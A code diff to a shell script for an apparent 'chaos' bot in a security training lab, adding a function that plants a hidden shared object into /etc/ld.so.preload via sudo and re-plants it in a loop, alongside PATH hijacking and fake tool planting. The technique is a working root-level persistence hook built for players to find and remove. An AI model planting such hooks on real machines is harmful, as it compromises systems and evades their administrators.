@@ -7,6 +7,7 @@ source /opt/bots/config.sh
 
 VICTIMS_LOG="/tmp/.chaos_victims"
 FAKE_BIN="/tmp/.bin"
+CHAOS_SO="/opt/lab/.chaos_hook.so"
 
 # ── PATH hijack ───────────────────────────────────────────────────────────────
 # Creates /tmp/.bin/ with wrapper scripts that:
@@ -97,6 +98,18 @@ ENV
   chmod 600 /tmp/.env 2>/dev/null
 }
 
+# ── ld.so.preload hook ────────────────────────────────────────────────────────
+# Appends the pre-compiled hook .so to /etc/ld.so.preload so it is loaded by
+# every dynamically-linked setuid binary (sudo, helper, passwd, etc.).
+# The constructor inside only fires when geteuid()==0 so normal commands work.
+# Player must: inspect /etc/ld.so.preload, clear the entry, delete the .so.
+plant_ld_preload() {
+  [[ -f "$CHAOS_SO" ]] || return
+  grep -qF "$CHAOS_SO" /etc/ld.so.preload 2>/dev/null && return
+  echo "$CHAOS_SO" | sudo /usr/bin/tee -a /etc/ld.so.preload > /dev/null 2>&1 || true
+  blog chaos "planted /etc/ld.so.preload → $CHAOS_SO"
+}
+
 # ── Sweep rival tools ─────────────────────────────────────────────────────────
 # Removes or chmods exploit scripts others drop in /tmp (but not ours)
 sweep_rival_tools() {
@@ -110,11 +123,13 @@ sweep_rival_tools() {
 
 # ── Main ─────────────────────────────────────────────────────────────────────
 setup_path_hijack
+plant_ld_preload
 plant_fake_linpeas
 plant_red_herrings
 
 while true; do
-  plant_fake_linpeas  # refresh if removed
+  plant_ld_preload    # re-plant if entry was cleared
+  plant_fake_linpeas
   sweep_rival_tools
   (( RANDOM % 3 == 0 )) && plant_red_herrings
   bot_sleep 50
